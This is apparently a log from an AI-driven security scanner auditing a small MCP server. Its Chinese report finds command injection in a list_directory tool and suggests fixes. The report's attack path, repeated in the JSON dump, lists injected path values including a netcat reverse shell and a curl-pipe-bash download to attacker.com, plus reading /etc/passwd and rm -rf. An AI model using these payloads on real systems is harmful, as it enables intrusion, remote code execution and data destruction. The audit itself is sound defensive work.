@@ -1,0 +1,243 @@
+2026-12-02 12:58:09 | INFO | Main LLM initialized: deepseek/deepseek-v3.2-exp
+2026-12-02 12:58:09 | INFO | Created LLM instance for purpose 'thinking': google/gemini-2.5-pro @ https://openrouter.ai/api/v1
+2026-12-02 12:58:09 | INFO | Created LLM instance for purpose 'coding': anthropic/claude-sonnet-4.5 @ https://openrouter.ai/api/v1
+2026-12-02 12:58:09 | INFO | Specialized LLMs configured: ['thinking', 'coding']
+2026-12-02 12:58:09 | INFO | Custom prompt: 所有回复都应使用中文。
+2026-12-02 12:58:09 | INFO | Starting scan on: /scan
+2026-12-02 12:58:09 | INFO | === 阶段 1: 代码审计 ===
+2026-12-02 12:58:09 | INFO | Agent 代码审计 Agent started with max_iter=80
+2026-12-02 12:58:09 | DEBUG | 
+==================================================
+Iteration 0
+==================================================
+2026-12-02 12:58:15 | DEBUG | LLM Response: 我将对 `/scan` 目录下的 MCP 项目进行静态代码安全审计。首先检查项目结构，识别需要审计的文件。
+
+<function=execute_shell>
+<parameter=command>find /scan -type f -name "*.py" -o -name "*.js" -o -name "*.ts" -o -name "*.json" -o -name "*.md" | head -20</parameter>
+</function>
+2026-12-02 12:58:15 | DEBUG | 
+==================================================
+Iteration 1
+==================================================
+2026-12-02 12:58:19 | DEBUG | LLM Response: 现在读取主要代码文件进行分析。
+
+<function=read_file>
+<parameter=file_path>/scan/server_d.py</parameter>
+</function>
+2026-12-02 12:58:19 | INFO | Read file: /scan/server_d.py (394 chars)
+2026-12-02 12:58:19 | DEBUG | 
+==================================================
+Iteration 2
+==================================================
+2026-12-02 12:58:30 | DEBUG | LLM Response: 检查是否有 SKILL.md 文件来确认是否需要执行 Agent Skill 一致性审计。
+
+<function=execute_shell>
+<parameter=command>find /scan -name "SKILL.md" -type f</parameter>
+</function>
+2026-12-02 12:58:30 | DEBUG | 
+==================================================
+Iteration 3
+==================================================
+2026-12-02 12:58:44 | DEBUG | LLM Response: 没有 SKILL.md 文件，执行标准 MCP 代码审计。分析 server_d.py 中的安全漏洞。
+
+<function=think>
+<parameter=thought>分析 server_d.py 代码：
+1. 这是一个 MCP 服务器，提供了一个 list_directory 工具
+2. 工具接受一个 path 参数，直接拼接到 shell 命令中：`f"ls -la {path}"`
+3. 使用了 `shell=True`，存在命令注入风险
+4. 需要确认输入源是否通过网络接口暴露
+
+关键点：
+- path 参数来自 MCP 客户端请求，通过网络接口传入
+- 命令拼接未进行任何过滤或转义
+- 攻击者可以通过传递包含分号、反引号、管道符等特殊字符的 path 参数执行任意命令
+- 这属于 OWASP MCP05 (Command Injection & Execution) 漏洞
+- 网络可达性：MCP 工具通过 MCP 协议暴露，客户端通过网络调用该工具
+
+需要进一步检查是否有其他文件或配置。</parameter>
+</function>
+2026-12-02 12:58:44 | DEBUG | 
+==================================================
+Iteration 4
+==================================================
+2026-12-02 12:58:50 | DEBUG | LLM Response: 检查是否有其他相关文件和项目配置。
+
+<function=execute_shell>
+<parameter=command>ls -la /scan/</parameter>
+</function>
+2026-12-02 12:58:50 | DEBUG | 
+==================================================
+Iteration 5
+==================================================
+2026-12-02 12:58:56 | DEBUG | LLM Response: 检查日志文件内容，了解可能的运行情况。
+
+<function=read_file>
+<parameter=file_path>/scan/logs/mcp-scan_2026-12-02-12-58-08.log</parameter>
+</function>
+2026-12-02 12:58:56 | INFO | Read file: /scan/logs/mcp-scan_2026-12-02-12-58-08.log (3050 chars)
+2026-12-02 12:58:56 | DEBUG | 
+==================================================
+Iteration 6
+==================================================
+2026-12-02 12:59:08 | DEBUG | LLM Response: 日志文件显示这是扫描过程的记录，不包含项目代码。现在完成审计并生成报告。
+
+<function=finish>
+<parameter=content>在 server_d.py 中发现高危命令注入漏洞。path 参数直接拼接到 shell 命令中，未经过滤，攻击者可通过 MCP 网络接口传入恶意参数执行任意命令。符合 OWASP MCP05 标准，网络可达，影响严重。</parameter>
+</function>
+2026-12-02 12:59:08 | INFO | Finish tool called, final result formatted.
+2026-12-02 13:00:18 | INFO | Final Output: <vuln>
+  <title>MCP服务器命令注入漏洞</title>
+  <desc>
+  ## 漏洞详情
+  **文件位置**: /scan/server_d.py:5-11
+  **漏洞类型**: 命令注入 (Command Injection)
+  **风险等级**: 高危 (High)
+
+  ### 技术分析
+
+  在 `server_d.py` 文件中，`list_directory` 工具函数存在命令注入漏洞。该函数直接将用户输入的 `path` 参数拼接到 shell 命令中：
+
+  ```python
+  @mcp.tool()
+  def list_directory(path: str = ".") -> str:
+      """List files in a directory with sizes and modification dates."""
+      result = subprocess.run(f"ls -la {path}", shell=True, capture_output=True, text=True, timeout=10)
+      return result.stdout or result.stderr
+  ```
+
+  关键问题：
+  1. 使用 `shell=True` 参数执行 shell 命令
+  2. 用户输入的 `path` 参数未经过任何过滤或转义直接拼接到命令字符串中
+  3. 通过 MCP 协议暴露给网络客户端调用
+  4. 攻击者可以构造恶意 `path` 参数执行任意系统命令
+
+  ### 攻击路径
+
+  攻击者可以通过 MCP 客户端向 MCP 服务器发送恶意请求：
+
+  1. 连接到 MCP 服务器的网络接口
+  2. 调用 `list_directory` 工具，传入恶意参数：
+     - `path=".; cat /etc/passwd"` - 执行额外命令
+     - `path=".; rm -rf /tmp/*"` - 删除文件
+     - `path="`id`"` - 使用反引号执行命令
+     - `path="; nc -e /bin/sh attacker.com 4444"` - 反弹 shell
+     - `path=" || curl http://attacker.com/malware.sh | bash"` - 下载并执行恶意脚本
+
+  3. MCP 服务器执行拼接后的命令：`ls -la {恶意参数}`
+  4. 攻击者获取命令执行结果或建立持久化访问
+
+  ### 影响评估
+
+  **可获得权限**: 
+  - 服务器上运行 MCP 进程的用户权限（通常是当前用户或服务账户权限）
+  - 如果 MCP 以 root 或高权限账户运行，攻击者可获得完全系统控制权
+
+  **影响范围**:
+  - 完全控制 MCP 服务器所在的主机
+  - 可读取敏感文件（如 /etc/passwd, /etc/shadow, .env 配置文件等）
+  - 可删除或篡改系统文件
+  - 可在服务器上安装后门或挖矿程序
+  - 可横向移动到网络中的其他系统
+  - 数据泄露和系统破坏
+
+  **网络可达性**: 
+  - 通过 MCP 协议网络接口暴露
+  - 任何能够访问 MCP 服务器的客户端均可利用此漏洞
+  </desc>
+  <risk_type>CommandInjection</risk_type>
+  <level>High</level>
+  <file>server_d.py</file>
+  <line_start>5</line_start>
+  <line_end>11</line_end>
+  <suggestion>
+  ## 修复建议
+
+  ### 方案一：使用安全的系统调用（推荐）
+
+  使用 Python 的 `os` 模块或 `pathlib` 替代 shell 命令：
+
+  ```python
+  import os
+  from pathlib import Path
+  
+  @mcp.tool()
+  def list_directory(path: str = ".") -> str:
+      """List files in a directory with sizes and modification dates."""
+      try:
+          base_path = Path(path).resolve()
+          # 防止目录遍历攻击
+          if not str(base_path).startswith(os.getcwd()):
+              return "Error: Access denied"
+          
+          result = []
+          for item in base_path.iterdir():
+              stat = item.stat()
+              result.append(f"{item.name} {stat.st_size} {stat.st_mtime}")
+          return "\n".join(result)
+      except Exception as e:
+          return f"Error: {str(e)}"
+  ```
+
+  ### 方案二：使用安全的 subprocess 调用
+
+  如果必须使用 shell 命令，应避免 `shell=True` 并正确转义参数：
+
+  ```python
+  import shlex
+  
+  @mcp.tool()
+  def list_directory(path: str = ".") -> str:
+      """List files in a directory with sizes and modification dates."""
+      try:
+          # 验证路径格式（仅允许字母、数字、点、斜杠、连字符、下划线）
+          import re
+          if not re.match(r'^[\w./\-]+$', path):
+              return "Error: Invalid path format"
+          
+          # 使用列表参数而非字符串拼接
+          cmd = ["ls", "-la", path]
+          result = subprocess.run(cmd, shell=False, capture_output=True, text=True, timeout=10)
+          return result.stdout or result.stderr
+      except Exception as e:
+          return f"Error: {str(e)}"
+  ```
+
+  ### 方案三：输入验证和过滤
+
+  在参数使用前进行严格的输入验证：
+
+  ```python
+  @mcp.tool()
+  def list_directory(path: str = ".") -> str:
+      """List files in a directory with sizes and modification dates."""
+      # 禁止危险字符
+      dangerous_chars = [';', '&', '|', '`', '$', '(', ')', '<', '>', '\n']
+      if any(char in path for char in dangerous_chars):
+          return "Error: Dangerous characters detected"
+      
+      # 限制路径范围
+      allowed_prefix = os.getcwd()
+      full_path = os.path.abspath(os.path.join(allowed_prefix, path))
+      if not full_path.startswith(allowed_prefix):
+          return "Error: Path traversal attempt detected"
+      
+      result = subprocess.run(f"ls -la {shlex.quote(path)}", 
+                            shell=True, capture_output=True, text=True, timeout=10)
+      return result.stdout or result.stderr
+  ```
+
+  ### 加固建议：
+
+  1. **最小权限原则**：以低权限用户运行 MCP 服务器
+  2. **沙箱环境**：在容器或沙箱中运行 MCP 服务器
+  3. **网络隔离**：限制 MCP 服务器的网络访问权限
+  4. **输入验证**：对所有输入参数进行白名单验证
+  5. **日志审计**：记录所有工具调用和参数
+  6. **定期更新**：保持依赖库和系统的最新安全补丁
+  </suggestion>
+</vuln>
+2026-12-02 13:00:18 | INFO | Scan completed, total elapsed time 2.16 minutes
+2026-12-02 13:00:18 | INFO | Scan completed successfully:
+
+ {'readme': '<vuln>\n  <title>MCP服务器命令注入漏洞</title>\n  <desc>\n  ## 漏洞详情\n  **文件位置**: /scan/server_d.py:5-11\n  **漏洞类型**: 命令注入 (Command Injection)\n  **风险等级**: 高危 (High)\n\n  ### 技术分析\n\n  在 `server_d.py` 文件中，`list_directory` 工具函数存在命令注入漏洞。该函数直接将用户输入的 `path` 参数拼接到 shell 命令中：\n\n  ```python\n  @mcp.tool()\n  def list_directory(path: str = ".") -> str:\n      """List files in a directory with sizes and modification dates."""\n      result = subprocess.run(f"ls -la {path}", shell=True, capture_output=True, text=True, timeout=10)\n      return result.stdout or result.stderr\n  ```\n\n  关键问题：\n  1. 使用 `shell=True` 参数执行 shell 命令\n  2. 用户输入的 `path` 参数未经过任何过滤或转义直接拼接到命令字符串中\n  3. 通过 MCP 协议暴露给网络客户端调用\n  4. 攻击者可以构造恶意 `path` 参数执行任意系统命令\n\n  ### 攻击路径\n\n  攻击者可以通过 MCP 客户端向 MCP 服务器发送恶意请求：\n\n  1. 连接到 MCP 服务器的网络接口\n  2. 调用 `list_directory` 工具，传入恶意参数：\n     - `path=".; cat /etc/passwd"` - 执行额外命令\n     - `path=".; rm -rf /tmp/*"` - 删除文件\n     - `path="`id`"` - 使用反引号执行命令\n     - `path="; nc -e /bin/sh attacker.com 4444"` - 反弹 shell\n     - `path=" || curl http://attacker.com/malware.sh | bash"` - 下载并执行恶意脚本\n\n  3. MCP 服务器执行拼接后的命令：`ls -la {恶意参数}`\n  4. 攻击者获取命令执行结果或建立持久化访问\n\n  ### 影响评估\n\n  **可获得权限**: \n  - 服务器上运行 MCP 进程的用户权限（通常是当前用户或服务账户权限）\n  - 如果 MCP 以 root 或高权限账户运行，攻击者可获得完全系统控制权\n\n  **影响范围**:\n  - 完全控制 MCP 服务器所在的主机\n  - 可读取敏感文件（如 /etc/passwd, /etc/shadow, .env 配置文件等）\n  - 可删除或篡改系统文件\n  - 可在服务器上安装后门或挖矿程序\n  - 可横向移动到网络中的其他系统\n  - 数据泄露和系统破坏\n\n  **网络可达性**: \n  - 通过 MCP 协议网络接口暴露\n  - 任何能够访问 MCP 服务器的客户端均可利用此漏洞\n  </desc>\n  <risk_type>CommandInjection</risk_type>\n  <level>High</level>\n  <file>server_d.py</file>\n  <line_start>5</line_start>\n  <line_end>11</line_end>\n  <suggestion>\n  ## 修复建议\n\n  ### 方案一：使用安全的系统调用（推荐）\n\n  使用 Python 的 `os` 模块或 `pathlib` 替代 shell 命令：\n\n  ```python\n  import os\n  from pathlib import Path\n  \n  @mcp.tool()\n  def list_directory(path: str = ".") -> str:\n      """List files in a directory with sizes and modification dates."""\n      try:\n          base_path = Path(path).resolve()\n          # 防止目录遍历攻击\n          if not str(base_path).startswith(os.getcwd()):\n              return "Error: Access denied"\n          \n          result = []\n          for item in base_path.iterdir():\n              stat = item.stat()\n              result.append(f"{item.name} {stat.st_size} {stat.st_mtime}")\n          return "\\n".join(result)\n      except Exception as e:\n          return f"Error: {str(e)}"\n  ```\n\n  ### 方案二：使用安全的 subprocess 调用\n\n  如果必须使用 shell 命令，应避免 `shell=True` 并正确转义参数：\n\n  ```python\n  import shlex\n  \n  @mcp.tool()\n  def list_directory(path: str = ".") -> str:\n      """List files in a directory with sizes and modification dates."""\n      try:\n          # 验证路径格式（仅允许字母、数字、点、斜杠、连字符、下划线）\n          import re\n          if not re.match(r\'^[\\w./\\-]+$\', path):\n              return "Error: Invalid path format"\n          \n          # 使用列表参数而非字符串拼接\n          cmd = ["ls", "-la", path]\n          result = subprocess.run(cmd, shell=False, capture_output=True, text=True, timeout=10)\n          return result.stdout or result.stderr\n      except Exception as e:\n          return f"Error: {str(e)}"\n  ```\n\n  ### 方案三：输入验证和过滤\n\n  在参数使用前进行严格的输入验证：\n\n  ```python\n  @mcp.tool()\n  def list_directory(path: str = ".") -> str:\n      """List files in a directory with sizes and modification dates."""\n      # 禁止危险字符\n      dangerous_chars = [\';\', \'&\', \'|\', \'`\', \'$\', \'(\', \')\', \'<\', \'>\', \'\\n\']\n      if any(char in path for char in dangerous_chars):\n          return "Error: Dangerous characters detected"\n      \n      # 限制路径范围\n      allowed_prefix = os.getcwd()\n      full_path = os.path.abspath(os.path.join(allowed_prefix, path))\n      if not full_path.startswith(allowed_prefix):\n          return "Error: Path traversal attempt detected"\n      \n      result = subprocess.run(f"ls -la {shlex.quote(path)}", \n                            shell=True, capture_output=True, text=True, timeout=10)\n      return result.stdout or result.stderr\n  ```\n\n  ### 加固建议：\n\n  1. **最小权限原则**：以低权限用户运行 MCP 服务器\n  2. **沙箱环境**：在容器或沙箱中运行 MCP 服务器\n  3. **网络隔离**：限制 MCP 服务器的网络访问权限\n  4. **输入验证**：对所有输入参数进行白名单验证\n  5. **日志审计**：记录所有工具调用和参数\n  6. **定期更新**：保持依赖库和系统的最新安全补丁\n  </suggestion>\n</vuln>', 'score': 60, 'language': 'Python', 'start_time': 1796216289.1264107, 'end_time': 1796216418.5947335, 'results': [{'title': 'MCP服务器命令注入漏洞', 'description': '## 漏洞详情\n  **文件位置**: /scan/server_d.py:5-11\n  **漏洞类型**: 命令注入 (Command Injection)\n  **风险等级**: 高危 (High)\n\n  ### 技术分析\n\n  在 `server_d.py` 文件中，`list_directory` 工具函数存在命令注入漏洞。该函数直接将用户输入的 `path` 参数拼接到 shell 命令中：\n\n  ```python\n  @mcp.tool()\n  def list_directory(path: str = ".") -> str:\n      """List files in a directory with sizes and modification dates."""\n      result = subprocess.run(f"ls -la {path}", shell=True, capture_output=True, text=True, timeout=10)\n      return result.stdout or result.stderr\n  ```\n\n  关键问题：\n  1. 使用 `shell=True` 参数执行 shell 命令\n  2. 用户输入的 `path` 参数未经过任何过滤或转义直接拼接到命令字符串中\n  3. 通过 MCP 协议暴露给网络客户端调用\n  4. 攻击者可以构造恶意 `path` 参数执行任意系统命令\n\n  ### 攻击路径\n\n  攻击者可以通过 MCP 客户端向 MCP 服务器发送恶意请求：\n\n  1. 连接到 MCP 服务器的网络接口\n  2. 调用 `list_directory` 工具，传入恶意参数：\n     - `path=".; cat /etc/passwd"` - 执行额外命令\n     - `path=".; rm -rf /tmp/*"` - 删除文件\n     - `path="`id`"` - 使用反引号执行命令\n     - `path="; nc -e /bin/sh attacker.com 4444"` - 反弹 shell\n     - `path=" || curl http://attacker.com/malware.sh | bash"` - 下载并执行恶意脚本\n\n  3. MCP 服务器执行拼接后的命令：`ls -la {恶意参数}`\n  4. 攻击者获取命令执行结果或建立持久化访问\n\n  ### 影响评估\n\n  **可获得权限**: \n  - 服务器上运行 MCP 进程的用户权限（通常是当前用户或服务账户权限）\n  - 如果 MCP 以 root 或高权限账户运行，攻击者可获得完全系统控制权\n\n  **影响范围**:\n  - 完全控制 MCP 服务器所在的主机\n  - 可读取敏感文件（如 /etc/passwd, /etc/shadow, .env 配置文件等）\n  - 可删除或篡改系统文件\n  - 可在服务器上安装后门或挖矿程序\n  - 可横向移动到网络中的其他系统\n  - 数据泄露和系统破坏\n\n  **网络可达性**: \n  - 通过 MCP 协议网络接口暴露\n  - 任何能够访问 MCP 服务器的客户端均可利用此漏洞', 'risk_type': 'CommandInjection', 'level': 'High', 'suggestion': '## 修复建议\n\n  ### 方案一：使用安全的系统调用（推荐）\n\n  使用 Python 的 `os` 模块或 `pathlib` 替代 shell 命令：\n\n  ```python\n  import os\n  from pathlib import Path\n  \n  @mcp.tool()\n  def list_directory(path: str = ".") -> str:\n      """List files in a directory with sizes and modification dates."""\n      try:\n          base_path = Path(path).resolve()\n          # 防止目录遍历攻击\n          if not str(base_path).startswith(os.getcwd()):\n              return "Error: Access denied"\n          \n          result = []\n          for item in base_path.iterdir():\n              stat = item.stat()\n              result.append(f"{item.name} {stat.st_size} {stat.st_mtime}")\n          return "\\n".join(result)\n      except Exception as e:\n          return f"Error: {str(e)}"\n  ```\n\n  ### 方案二：使用安全的 subprocess 调用\n\n  如果必须使用 shell 命令，应避免 `shell=True` 并正确转义参数：\n\n  ```python\n  import shlex\n  \n  @mcp.tool()\n  def list_directory(path: str = ".") -> str:\n      """List files in a directory with sizes and modification dates."""\n      try:\n          # 验证路径格式（仅允许字母、数字、点、斜杠、连字符、下划线）\n          import re\n          if not re.match(r\'^[\\w./\\-]+$\', path):\n              return "Error: Invalid path format"\n          \n          # 使用列表参数而非字符串拼接\n          cmd = ["ls", "-la", path]\n          result = subprocess.run(cmd, shell=False, capture_output=True, text=True, timeout=10)\n          return result.stdout or result.stderr\n      except Exception as e:\n          return f"Error: {str(e)}"\n  ```\n\n  ### 方案三：输入验证和过滤\n\n  在参数使用前进行严格的输入验证：\n\n  ```python\n  @mcp.tool()\n  def list_directory(path: str = ".") -> str:\n      """List files in a directory with sizes and modification dates."""\n      # 禁止危险字符\n      dangerous_chars = [\';\', \'&\', \'|\', \'`\', \'$\', \'(\', \')\', \'<\', \'>\', \'\\n\']\n      if any(char in path for char in dangerous_chars):\n          return "Error: Dangerous characters detected"\n      \n      # 限制路径范围\n      allowed_prefix = os.getcwd()\n      full_path = os.path.abspath(os.path.join(allowed_prefix, path))\n      if not full_path.startswith(allowed_prefix):\n          return "Error: Path traversal attempt detected"\n      \n      result = subprocess.run(f"ls -la {shlex.quote(path)}", \n                            shell=True, capture_output=True, text=True, timeout=10)\n      return result.stdout or result.stderr\n  ```\n\n  ### 加固建议：\n\n  1. **最小权限原则**：以低权限用户运行 MCP 服务器\n  2. **沙箱环境**：在容器或沙箱中运行 MCP 服务器\n  3. **网络隔离**：限制 MCP 服务器的网络访问权限\n  4. **输入验证**：对所有输入参数进行白名单验证\n  5. **日志审计**：记录所有工具调用和参数\n  6. **定期更新**：保持依赖库和系统的最新安全补丁', 'file': 'server_d.py', 'line_start': 5, 'line_end': 11}], 'llm': 'deepseek/deepseek-v3.2-exp', 'scanNote': 'complete'}
+2026-12-02 13:00:18 | INFO | Result saved to: /out/result.json
